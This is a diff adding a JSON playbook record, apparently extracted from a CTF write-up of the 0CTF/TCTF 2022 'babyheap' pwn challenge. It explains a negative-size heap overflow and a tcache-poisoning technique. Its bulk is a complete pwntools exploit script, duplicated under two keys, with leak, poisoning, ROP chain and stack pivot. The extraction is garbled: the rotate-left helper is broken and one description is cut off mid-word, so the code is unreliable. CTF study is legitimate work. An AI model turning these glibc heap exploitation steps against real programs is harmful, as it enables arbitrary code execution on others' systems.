@@ -1,0 +1,194 @@
+{
+  "id": "nobodyisnobody-write-ups-e020591cd009",
+  "technique_id": "TECH-3900BE51A616C142",
+  "name": "babyheap",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "seccomp",
+  "platform": "0 CTF.TCTF.2022",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "was a pwn challenge from 0CTF/TCTF 2022 edition This challenge is typical note app with vuln. A heap challenge based on libc-2.35 , last ubuntu 22.04 libc at the time of writing.. so no hooks.. classic menu from early classical ctf period.. The program has a seccomp in place, that limit us to open/read/write ROP, no execve..so no one-gadgets too..",
+  "concept": "was a pwn challenge from 0CTF/TCTF 2022 edition This challenge is typical note app with vuln. A heap challenge based on libc-2.35 , last ubuntu 22.04 libc at the time of writing.. so no hooks.. classic menu from early classical ctf period.. The program has a seccomp in place, that limit us to open/read/write ROP, no execve..so no one-gadgets too..",
+  "objective": "Reproduce the documented solution for babyheap and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Bug",
+    "Exploit: leak",
+    "Exploit: do the tcache poisonning dance two times.."
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "nobodyisnobody/write-ups",
+    "url": "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/0CTF.TCTF.2022/pwn/babyheap/README.md",
+    "author": "nobodyisnobody",
+    "license": "not stated",
+    "path": "0CTF.TCTF.2022/pwn/babyheap/README.md",
+    "commit": "b9cec85168dd73a9e9329b44420024c64f48b8c1",
+    "retrieved_at": "2026-11-26T14:00:21.007655+00:00",
+    "content_sha256": "2a510067d63e0a1a9a5df3dc6cd2a34c56a73e85e696327336358420b66c2410",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "e798eb72a5d96e8eb2b4e434953c334c3195ab6780b91a3c770a3b44e352820f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/0CTF.TCTF.2022/pwn/babyheap/README.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/0CTF.TCTF.2022/pwn/babyheap/README.md"
+  ],
+  "source_repository": "nobodyisnobody/write-ups",
+  "author": "nobodyisnobody",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T14:00:21.007705+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "babyheap",
+      "rop",
+      "0 CTF.TCTF.2022"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "bug",
+      "phase": "analysis",
+      "title": "Bug",
+      "action": "Bug is at Update function below. We can pass negative value to this Size and earn almost unlimited heap overflow.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "else {\n    printf(\"Size: \");\n    lVar2 = r_get_int();\n    if (*(long *)(param_1 + (long)(int)uVar1 * 0x18 + 8) < lVar2) {\n      puts(\"Invalid Size\");\n    }\n    else {\n      printf(\"Content: \");\n      get_bytes(*(undefined8 *)(param_1 + (long)(int)uVar1 * 0x18 + 0x10),lVar2);\n      printf(\"Chunk %d Updated\\n\",(ulong)uVar1);\n    }\n  }\n  return;",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit: leak",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-leak",
+      "phase": "exploitation",
+      "title": "Exploit: leak",
+      "action": "Since no UAF & null terminated inputs, we chose to create overlap chunk to get leak. The plan is as follows. 1. Arrange the chunks as below. 2. Free #4 to consolidate chunk with #1 3. Alloc some chunks to overlap main_arena's address and #3 4. free #6 to chain unsortedbin for heap leak 5. view #2 to leak libc + heap\n\nDocumented artifact:\nChunk #0    [ALLOC] <-- to edit #1 header\nChunk #1    [FREE ] <-- unsortedbin with fake header\nChunk #2    [ALLOC] <-- for leak\nChunk #3    [ALLOC] <-- for tcache poisoning\nChunk #4    [ALLOC] <-- make prev inuse: false\nChunk #5    [ALLOC] <-- guard chunk\nChunk #6    [ALLOC] <-- bigger than 0x420\nChunk #7    [ALLOC] <-- guard chunk\nChunk #8-15 [FREE ] <-- fill tcache",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit: do the tcache poisonning dance two times..",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-do-the-tcache-poisonning-dance-two-times",
+      "phase": "exploitation",
+      "title": "Exploit: do the tcache poisonning dance two times..",
+      "action": "So for exploitation we will use a classical tcache poisonning attack, wich is easy with heap overflow. We just have to free at least 2 chunks… then overwrite their fd pointer with the heap overflow. We will reuse the same method to achieve code execution than in ezvm challenge from this ctf. https://github.com/nobodyisnobody/write-ups/tree/main/0CTF.TCTF.2022/pwn/ezvm We will create a fake dtor_list table in tls-storage zone just before libc. the call_tls_dtors() will also permit us to set rdx r",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\ncontext.arch = 'amd64'\ncontext.log_level = 'error'\n\nTARGET = './babyheap'\nHOST = '{target_ip}'\nPORT = 2204\n\nelf = ELF(TARGET)\nlibc = ELF('./libc.so.6')\n\nif not args.REMOTE:\n  r = process(TARGET)\nelse:\n  r = remote(HOST, PORT)\n\ndef a(size, data):\n\tr.sendlineafter(b'mand: ', b'1')\n\tr.sendlineafter(b'Size: ', str(size).encode())\n\tr.sendlineafter(b'tent: ', data)\n\ndef e(idx, data, size=-1):\n\tr.sendlineafter(b'mand: ', b'2')\n\tr.sendlineafter(b'ndex: ', str(idx).encode())\n\tr.sendlineafter(b'Size: ', str(size).encode())\n\tr.sendlineafter(b'tent: ', data)\n\ndef d(idx):\n\tr.sendlineafter(b'mand: ', b'3')\n\tr.sendlineafter(b'ndex: ', str(idx).encode())\n\ndef v(idx):\n\tr.sendlineafter(b'mand: ', b'4')\n\tr.sendlineafter(b'ndex: ', str(idx).encode())\n\n# function to rotate left\nrol = lambda val, r_bits, max_bits: \\\n    (val > (max_bits-(r_bits%max_bits)))\n\n#----------------------------------------------------\n\na(0xf8, b'11111111')\na(0xf8, b'22222222')\na(0x48, b'33333333') #2\na(0x48, b'44444444') #3\na(0x48, b'........') #4\na(0x48, b'........') #5\na(0xf8, b'55555555')\na(0x28, b'66666666')\nfor i in range(7):\n\ta(0xf8, b'a')\n\nfor i in range(7):\n\td(14-i)\n\na(0x418, b'cccccccc') #8\na(0x18, b'cccccccc')\n\nd(1)\ne(0, b'!'*0xf8+p64(0x241)[:-1])\ne(5, b'!'*0x40+p64(0x240))\n\nd(6)\na(0x78, b'aaaaaaaa')\na(0x78, b'bbbbbbbb')\n\nd(8)\nv(2)\nr.recvuntil(b'[2]: ')\nleak = u64(r.recv(8))\nprint(f\"leak: {leak:x}\")\nlibc.address = leak - 0x219ce0\nstdout = libc.sym['_IO_2_1_stdout_']\nenviron = libc.sym['environ']\nleak = u64(r.recv(8))\nprint(f\"leak: {leak:x}\")\nheap = leak - 0xe00\ndef mangle(v):\n\treturn v ^ (heap >> 12)\n\nrop = ROP(libc)\n\nprint(f\"base: {libc.address:x}\")\nprint(f\"heap: {heap:x}\")\n\npayload = b''\npayload += b'@'*0xf8\npayload += flat(0x81)\npayload += b'@'*0x78\npayload += flat(0x81)\npayload += b'@'*0x78\n\npayload += flat(0x51)\npayload += b'2'*0x48\npayload += flat(0x51)\npayload += b'3'*0x48\npayload += flat(0x51)\npayload += b'4'*0x48\npayload += flat(0x51)\npayload += b'5'*0x48\npayload += flat(0x81)[:-1]\n\ne(0, payload)\nd(3)\nd(2)\n\npayload = b''\npayload += b'@'*0xf8\npayload += flat(0x81)\npayload += b'@'*0x78\npayload += flat(0x81)\npayload += b'@'*0x78\n\npayload += flat(0x51)\n#payload += p64(mangle(stdout))\npayload += p64(mangle(libc.address - 0x2920))\npayload += b'2'*0x40\npayload += flat(0x51)\npayload += p64(mangle(0))\npayload += b'3'*0x40\npayload += flat(0x51)\npayload += b'4'*0x48\npayload += flat(0x51)\npayload += b'5'*0x48\npayload += flat(0x81)[:-1]\n\nover1 = b''\nover1 += p64(0)*5+p64(0x101)+p64( (libc.address-0x2890)^((heap+0x710)>>12) )\ne(7,over1)\ne(0, payload)\n\n#---------------------------------------------------------------\n# gagdets from libc\npop_rdi = rop.find_gadget(['pop rdi', 'ret'])[0]\npop_rsi = rop.find_gadget(['pop rsi', 'ret'])[0]\npop_rax_rdx_rbx = libc.address + 0x0000000000090528 # pop rax ; pop rdx ; pop rbx ; ret\npop_rax = rop.find_gadget(['pop rax', 'ret'])[0]\nxchg_eax_edi = libc.address + 0x000000000014a385 # xchg eax, edi ; ret\nxchg_eax_edx = libc.address + 0x00000000000cea5a # xchg eax, edx ; ret\nsyscall = libc.address + 0x0000000000091396 # syscall; ret;\n\na(0xf8, b'a1a1')\nropa = libc.address - 0x2890\n# our final ROP thant will dump the flag\nmyrop= b''\n# open(fname,O_RDONLY)  (8 qwords)\nmyrop += p64(0)+p64(pop_rdi)+p64(ropa+(29*8))+p64(pop_rsi)+p64(0)+p64(pop_rax)+p64(2)+p64(syscall)\n# read(fd,buff,256)   (8 qwords)\nmyrop += p64(xchg_eax_edi)+p64(pop_rsi)+p64(ropa+0x200)+p64(pop_rax_rdx_rbx)+p64(0)+p64(0x200)+p64(0)+p64(syscall)\n# write(fd,buff,256)   (8 qwords)\nmyrop += p64(xchg_eax_edx)+p64(pop_rdi)+p64(1)+p64(pop_rsi)+p64(ropa+0x200)+p64(pop_rax)+p64(1)+p64(syscall)\n#myrop += p64(pop_rdi)+p64(1)+p64(pop_rsi)+p64(ropa-0x200)+p64(pop_rax_rdx_rbx)+p64(1)+p64(0x100)+p64(0)+p64(syscall)\n# exit()   (5 qwords)\nmyrop += p64(pop_rax_rdx_rbx)+p64(60)+p64(0)+p64(0)+p64(syscall)\nif args.REMOTE:\n  myrop += b'/flag\\x00'\nelse:\n  myrop += b'flag.txt\\x00'\n\n#----------------------------------------------------\n# prepare our rop\na(0xf8, myrop)\n\n# gadget we will use to pivot on ROP\ngadget0 = libc.address + 0x000000000005a170 # mov rsp, rdx ; ret\n\n# trigger\na(0x48, b'aaaaaaaa')\nfake = b''\nfake += p64(0)+p64(libc.address-0x2900)+p64(0)*2\n\n# where do we jump, address need to be rotated left 17 bites , we will use a mov rsp,rdx / ret gadget to pivot on stack were we want\nfake +=  p64(rol(gadget0,0x11,64))  # where do we jump\nfake +=  p64(0xdeadbeef)\t# first arg goes in rdi\nfake +=  p64(0xdeadbeef)        # \nfake +=  p64(libc.address - 0x2888)        #  arg goes in rdx , so address of our ROP where we pivot ideally ready on heap\n\na(0x48, fake)\n# exit , so our rop will be executed\nr.sendlineafter(b'mand: ', b'5')\n\nr.interactive()\nr.close()",
+      "language": "python",
+      "tool": "",
+      "expected": "libc.address + 0x000000000005a170 # mov rsp, rdx ; ret",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "bug",
+      "phase": "analysis",
+      "title": "Bug",
+      "action": "Bug is at Update function below. We can pass negative value to this Size and earn almost unlimited heap overflow.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "else {\n    printf(\"Size: \");\n    lVar2 = r_get_int();\n    if (*(long *)(param_1 + (long)(int)uVar1 * 0x18 + 8) < lVar2) {\n      puts(\"Invalid Size\");\n    }\n    else {\n      printf(\"Content: \");\n      get_bytes(*(undefined8 *)(param_1 + (long)(int)uVar1 * 0x18 + 0x10),lVar2);\n      printf(\"Chunk %d Updated\\n\",(ulong)uVar1);\n    }\n  }\n  return;",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit: leak",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-leak",
+      "phase": "exploitation",
+      "title": "Exploit: leak",
+      "action": "Since no UAF & null terminated inputs, we chose to create overlap chunk to get leak. The plan is as follows. 1. Arrange the chunks as below. 2. Free #4 to consolidate chunk with #1 3. Alloc some chunks to overlap main_arena's address and #3 4. free #6 to chain unsortedbin for heap leak 5. view #2 to leak libc + heap\n\nDocumented artifact:\nChunk #0    [ALLOC] <-- to edit #1 header\nChunk #1    [FREE ] <-- unsortedbin with fake header\nChunk #2    [ALLOC] <-- for leak\nChunk #3    [ALLOC] <-- for tcache poisoning\nChunk #4    [ALLOC] <-- make prev inuse: false\nChunk #5    [ALLOC] <-- guard chunk\nChunk #6    [ALLOC] <-- bigger than 0x420\nChunk #7    [ALLOC] <-- guard chunk\nChunk #8-15 [FREE ] <-- fill tcache",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit: do the tcache poisonning dance two times..",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-do-the-tcache-poisonning-dance-two-times",
+      "phase": "exploitation",
+      "title": "Exploit: do the tcache poisonning dance two times..",
+      "action": "So for exploitation we will use a classical tcache poisonning attack, wich is easy with heap overflow. We just have to free at least 2 chunks… then overwrite their fd pointer with the heap overflow. We will reuse the same method to achieve code execution than in ezvm challenge from this ctf. https://github.com/nobodyisnobody/write-ups/tree/main/0CTF.TCTF.2022/pwn/ezvm We will create a fake dtor_list table in tls-storage zone just before libc. the call_tls_dtors() will also permit us to set rdx r",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\ncontext.arch = 'amd64'\ncontext.log_level = 'error'\n\nTARGET = './babyheap'\nHOST = '{target_ip}'\nPORT = 2204\n\nelf = ELF(TARGET)\nlibc = ELF('./libc.so.6')\n\nif not args.REMOTE:\n  r = process(TARGET)\nelse:\n  r = remote(HOST, PORT)\n\ndef a(size, data):\n\tr.sendlineafter(b'mand: ', b'1')\n\tr.sendlineafter(b'Size: ', str(size).encode())\n\tr.sendlineafter(b'tent: ', data)\n\ndef e(idx, data, size=-1):\n\tr.sendlineafter(b'mand: ', b'2')\n\tr.sendlineafter(b'ndex: ', str(idx).encode())\n\tr.sendlineafter(b'Size: ', str(size).encode())\n\tr.sendlineafter(b'tent: ', data)\n\ndef d(idx):\n\tr.sendlineafter(b'mand: ', b'3')\n\tr.sendlineafter(b'ndex: ', str(idx).encode())\n\ndef v(idx):\n\tr.sendlineafter(b'mand: ', b'4')\n\tr.sendlineafter(b'ndex: ', str(idx).encode())\n\n# function to rotate left\nrol = lambda val, r_bits, max_bits: \\\n    (val > (max_bits-(r_bits%max_bits)))\n\n#----------------------------------------------------\n\na(0xf8, b'11111111')\na(0xf8, b'22222222')\na(0x48, b'33333333') #2\na(0x48, b'44444444') #3\na(0x48, b'........') #4\na(0x48, b'........') #5\na(0xf8, b'55555555')\na(0x28, b'66666666')\nfor i in range(7):\n\ta(0xf8, b'a')\n\nfor i in range(7):\n\td(14-i)\n\na(0x418, b'cccccccc') #8\na(0x18, b'cccccccc')\n\nd(1)\ne(0, b'!'*0xf8+p64(0x241)[:-1])\ne(5, b'!'*0x40+p64(0x240))\n\nd(6)\na(0x78, b'aaaaaaaa')\na(0x78, b'bbbbbbbb')\n\nd(8)\nv(2)\nr.recvuntil(b'[2]: ')\nleak = u64(r.recv(8))\nprint(f\"leak: {leak:x}\")\nlibc.address = leak - 0x219ce0\nstdout = libc.sym['_IO_2_1_stdout_']\nenviron = libc.sym['environ']\nleak = u64(r.recv(8))\nprint(f\"leak: {leak:x}\")\nheap = leak - 0xe00\ndef mangle(v):\n\treturn v ^ (heap >> 12)\n\nrop = ROP(libc)\n\nprint(f\"base: {libc.address:x}\")\nprint(f\"heap: {heap:x}\")\n\npayload = b''\npayload += b'@'*0xf8\npayload += flat(0x81)\npayload += b'@'*0x78\npayload += flat(0x81)\npayload += b'@'*0x78\n\npayload += flat(0x51)\npayload += b'2'*0x48\npayload += flat(0x51)\npayload += b'3'*0x48\npayload += flat(0x51)\npayload += b'4'*0x48\npayload += flat(0x51)\npayload += b'5'*0x48\npayload += flat(0x81)[:-1]\n\ne(0, payload)\nd(3)\nd(2)\n\npayload = b''\npayload += b'@'*0xf8\npayload += flat(0x81)\npayload += b'@'*0x78\npayload += flat(0x81)\npayload += b'@'*0x78\n\npayload += flat(0x51)\n#payload += p64(mangle(stdout))\npayload += p64(mangle(libc.address - 0x2920))\npayload += b'2'*0x40\npayload += flat(0x51)\npayload += p64(mangle(0))\npayload += b'3'*0x40\npayload += flat(0x51)\npayload += b'4'*0x48\npayload += flat(0x51)\npayload += b'5'*0x48\npayload += flat(0x81)[:-1]\n\nover1 = b''\nover1 += p64(0)*5+p64(0x101)+p64( (libc.address-0x2890)^((heap+0x710)>>12) )\ne(7,over1)\ne(0, payload)\n\n#---------------------------------------------------------------\n# gagdets from libc\npop_rdi = rop.find_gadget(['pop rdi', 'ret'])[0]\npop_rsi = rop.find_gadget(['pop rsi', 'ret'])[0]\npop_rax_rdx_rbx = libc.address + 0x0000000000090528 # pop rax ; pop rdx ; pop rbx ; ret\npop_rax = rop.find_gadget(['pop rax', 'ret'])[0]\nxchg_eax_edi = libc.address + 0x000000000014a385 # xchg eax, edi ; ret\nxchg_eax_edx = libc.address + 0x00000000000cea5a # xchg eax, edx ; ret\nsyscall = libc.address + 0x0000000000091396 # syscall; ret;\n\na(0xf8, b'a1a1')\nropa = libc.address - 0x2890\n# our final ROP thant will dump the flag\nmyrop= b''\n# open(fname,O_RDONLY)  (8 qwords)\nmyrop += p64(0)+p64(pop_rdi)+p64(ropa+(29*8))+p64(pop_rsi)+p64(0)+p64(pop_rax)+p64(2)+p64(syscall)\n# read(fd,buff,256)   (8 qwords)\nmyrop += p64(xchg_eax_edi)+p64(pop_rsi)+p64(ropa+0x200)+p64(pop_rax_rdx_rbx)+p64(0)+p64(0x200)+p64(0)+p64(syscall)\n# write(fd,buff,256)   (8 qwords)\nmyrop += p64(xchg_eax_edx)+p64(pop_rdi)+p64(1)+p64(pop_rsi)+p64(ropa+0x200)+p64(pop_rax)+p64(1)+p64(syscall)\n#myrop += p64(pop_rdi)+p64(1)+p64(pop_rsi)+p64(ropa-0x200)+p64(pop_rax_rdx_rbx)+p64(1)+p64(0x100)+p64(0)+p64(syscall)\n# exit()   (5 qwords)\nmyrop += p64(pop_rax_rdx_rbx)+p64(60)+p64(0)+p64(0)+p64(syscall)\nif args.REMOTE:\n  myrop += b'/flag\\x00'\nelse:\n  myrop += b'flag.txt\\x00'\n\n#----------------------------------------------------\n# prepare our rop\na(0xf8, myrop)\n\n# gadget we will use to pivot on ROP\ngadget0 = libc.address + 0x000000000005a170 # mov rsp, rdx ; ret\n\n# trigger\na(0x48, b'aaaaaaaa')\nfake = b''\nfake += p64(0)+p64(libc.address-0x2900)+p64(0)*2\n\n# where do we jump, address need to be rotated left 17 bites , we will use a mov rsp,rdx / ret gadget to pivot on stack were we want\nfake +=  p64(rol(gadget0,0x11,64))  # where do we jump\nfake +=  p64(0xdeadbeef)\t# first arg goes in rdi\nfake +=  p64(0xdeadbeef)        # \nfake +=  p64(libc.address - 0x2888)        #  arg goes in rdx , so address of our ROP where we pivot ideally ready on heap\n\na(0x48, fake)\n# exit , so our rop will be executed\nr.sendlineafter(b'mand: ', b'5')\n\nr.interactive()\nr.close()",
+      "language": "python",
+      "tool": "",
+      "expected": "libc.address + 0x000000000005a170 # mov rsp, rdx ; ret",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T14:00:21.474816+00:00",
+  "updated_at": "2026-11-27T17:30:24.138289+00:00"
+}
